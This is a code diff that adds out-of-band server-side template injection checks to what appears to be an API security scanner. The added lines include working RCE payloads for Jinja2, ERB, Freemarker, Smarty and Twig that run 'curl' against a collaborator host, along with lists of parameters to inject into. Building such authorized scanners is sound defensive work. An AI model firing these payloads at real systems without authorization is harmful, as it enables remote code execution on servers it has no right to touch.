@@ -235,6 +235,42 @@ CMDI_PARAMS: list[str] = [
     "target",
 ]
 
+# SSTI (Server-Side Template Injection) payloads. These evaluate server-side and,
+# on a vulnerable engine, run a shell command that calls out to the collaborator
+# — confirming template injection *and* the resulting RCE out-of-band. Because
+# the payloads contain literal ``{{ }}`` / ``${ }`` braces, the collaborator host
+# is substituted via ``str.replace`` of the ``OAST_HOST`` sentinel (NOT
+# ``str.format``, which would choke on the template braces).
+_SSTI_HOST_SENTINEL = "OAST_HOST"
+SSTI_PAYLOAD_TEMPLATES: list[str] = [
+    # Jinja2 (Python) — os via the lipsum global's module globals.
+    "{{lipsum.__globals__['os'].popen('curl http://OAST_HOST/s').read()}}",
+    # Jinja2 (Python) — cycler global path.
+    "{{cycler.__init__.__globals__.os.popen('curl http://OAST_HOST/s').read()}}",
+    # Ruby ERB.
+    "<%= `curl http://OAST_HOST/s` %>",
+    # Apache Freemarker (Java).
+    "<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex('curl http://OAST_HOST/s')}",
+    # Smarty (PHP).
+    "{system('curl http://OAST_HOST/s')}",
+    # Twig (PHP) — filter/map to system.
+    "{{['curl http://OAST_HOST/s']|map('system')|join}}",
+]
+
+# Parameter / field names frequently rendered through a template engine.
+SSTI_PARAMS: list[str] = [
+    "template",
+    "name",
+    "content",
+    "message",
+    "subject",
+    "title",
+    "greeting",
+    "input",
+    "query",
+    "q",
+]
+
 # Signatures that indicate cloud metadata or internal-host content was reached.
 INTERNAL_TARGET_SIGNATURES = [
     "ami-id",
@@ -503,6 +539,8 @@ class SSRFTestingModule(OWASPModule):
             vectors.append("xxe")
         if getattr(self.config, "oast_cmdi", False):
             vectors.append("cmdi")
+        if getattr(self.config, "oast_ssti", False):
+            vectors.append("ssti")
         self.logger.info(
             "OAST enabled for out-of-band confirmation",
             server=client.server,
@@ -593,6 +631,14 @@ class SSRFTestingModule(OWASPModule):
             "without a shell, strict allow-list validation, and drop shell "
             "metacharacters.",
         ),
+        "ssti": (
+            "SSTI_OOB_CONFIRMED",
+            "API8",
+            "out-of-band SSTI (server-side template injection) with RCE",
+            "Never render user input as a template. Use a logic-less/sandboxed "
+            "engine, pass user data only as bound variables, and never "
+            "concatenate input into template source.",
+        ),
     }
 
     def _make_oast_finding(
@@ -670,6 +716,8 @@ class SSRFTestingModule(OWASPModule):
             await self._inject_oast_xxe(endpoint_url, method)
         if getattr(self.config, "oast_cmdi", False):
             await self._inject_oast_cmdi(endpoint_url, method)
+        if getattr(self.config, "oast_ssti", False):
+            await self._inject_oast_ssti(endpoint_url, method)
 
     async def _inject_oast_ssrf(self, endpoint_url: str, method: str) -> None:
         """Inject plain collaborator URLs into every SSRF injection point."""
@@ -757,6 +805,36 @@ class SSRFTestingModule(OWASPModule):
         await _inject("header", "User-Agent")
         if method.upper() in {"POST", "PUT", "PATCH"} and not self.safe_mode:
             for param in CMDI_PARAMS:
+                await _inject("body", param)
+
+    async def _inject_oast_ssti(self, endpoint_url: str, method: str) -> None:
+        """Inject server-side template-injection payloads that RCE out-of-band.
+
+        Covers the common engines (Jinja2, ERB, Freemarker, Smarty, Twig). Each
+        (param, engine-variant) pair gets a unique subdomain so a later DNS/HTTP
+        hit pinpoints the exact injection point and the engine that evaluated it.
+        """
+
+        async def _inject(injection_type: str, param: str) -> None:
+            for vidx, template in enumerate(SSTI_PAYLOAD_TEMPLATES):
+                host = self._mint_oast_host(
+                    endpoint_url, method, "ssti", injection_type, f"{param}#{vidx}"
+                )
+                payload = template.replace(_SSTI_HOST_SENTINEL, host)
+                if injection_type == "query":
+                    await self._probe(endpoint_url, method, params={param: payload})
+                elif injection_type == "body":
+                    await self._probe(
+                        endpoint_url,
+                        method,
+                        headers={"Content-Type": "application/json"},
+                        json={param: payload},
+                    )
+
+        for param in SSTI_PARAMS:
+            await _inject("query", param)
+        if method.upper() in {"POST", "PUT", "PATCH"} and not self.safe_mode:
+            for param in SSTI_PARAMS:
                 await _inject("body", param)
 
     async def _test_endpoint(
